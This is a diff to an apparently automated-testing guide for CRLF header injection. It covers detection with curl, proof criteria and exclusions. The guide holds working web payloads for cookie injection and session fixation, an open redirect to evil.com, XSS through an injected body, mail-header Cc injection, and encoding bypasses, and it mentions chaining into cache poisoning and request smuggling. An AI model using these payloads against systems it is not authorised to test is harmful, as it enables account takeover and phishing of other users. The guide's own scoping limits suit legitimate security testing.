@@ -11,8 +11,7 @@ metadata:
 On any param reflected into a response header (redirect `Location`, `Set-Cookie`, custom headers), inject `%0d%0a` + your own header. If it splits, you can set cookies (session fixation), inject a body (XSS), add a `Location` (open redirect), or poison a cache. Confirm by seeing your injected header in the raw response.
 
 ## Detection
-- Inject `%0d%0aX-CRLF-Test:injected` into the param, view the raw response for a new `X-CRLF-Test` header.
-- False positives: value reflected in the body (that's XSS, not CRLF) or the server URL-encodes `%0d%0a` back to literal text. Needs the newline to appear as a real header break in the raw bytes.
+- Inject `%0d%0aX-CRLF-Test:injected` into the param and read the answer with `curl -si`: the new header stands on a line of its own, above the empty line. osm proves it: load "proofs", prove_injection kind header, with {{osm}} after the value.
 
 ## Payloads
 Header / cookie injection (session fixation):
@@ -23,10 +22,11 @@ Open redirect:
 ```
 param=val%0d%0aLocation:%20https://evil.com
 ```
-Body injection -> XSS (split headers, add length + HTML):
+Body injection -> XSS (the empty line ends the headers, the rest is the page):
 ```
-%0d%0aContent-Length:35%0d%0aX-XSS-Protection:0%0d%0a%0d%0a23%0d%0a<svg%20onload=alert(document.domain)>%0d%0a0%0d%0a
+%0d%0aContent-Type:%20text/html%0d%0a%0d%0a<svg%20onload=alert(document.domain)>
 ```
+A browser shows no body for a 3xx with a good `Location`. There the break must come before `Location`, or `Location` must be empty (Chrome then shows the body).
 
 Mail headers (contact, invite, share and "send to a friend" forms: name, subject or sender goes into a mail's header):
 ```
@@ -36,8 +36,8 @@ email=first@example.com%0aCc:second@example.com
 Proof: the mail arrives at your second address too. Only addresses of yours, one mail per try. JSON bodies: `\r\n` in the string.
 
 ## Bypasses
-- `\r`/`\n` filtered: try `%0d%0a`, `%0a`, `%0d`, `%23%0d%0a`, or just `%0a` (some stacks accept LF-only).
-- UTF-8 overlong / char-stripping (Firefox): `嘊` (`%E5%98%8A`) -> `%0A`, `嘍` (`%E5%98%8D`) -> `%0D`:
+- `%0d%0a` filtered: `%0a` alone (many stacks take it), `%0d` alone, `%250d%250a` (decoded twice), `%23%0d%0a`.
+- A server that cuts each character down to its low byte turns `嘊` (U+560A, `%E5%98%8A`) into LF and `嘍` (U+560D, `%E5%98%8D`) into CR:
 ```
 %E5%98%8A%E5%98%8DSet-Cookie:%20x=1
 ```
@@ -46,6 +46,14 @@ Proof: the mail arrives at your second address too. Only addresses of yours, one
 - Set-Cookie -> session fixation -> ATO. Injected body -> reflected XSS -> session theft.
 - `Location` injection -> open redirect/phishing; with cache poisoning, persist the XSS/redirect for all users.
 - Also enables HTTP request splitting on HTTP/2 downgrades (chain into smuggling).
+
+## Proof
+- The `curl -si` output with your header on its own line; for XSS the script ran in a browser. One harmless header is enough.
+- Don't poison a shared cache: add a parameter nobody uses to the address (web-cache-deception).
+
+## Do not report
+- `%0d%0a` still encoded in the header, or your text in the body (that may be xss).
+- A 400 or 500 after the line break: most servers and frameworks refuse it today, and that is the refusal.
 
 ## Tools
 - Burp Repeater (view raw response), Collaborator for cache-poisoning confirmation.
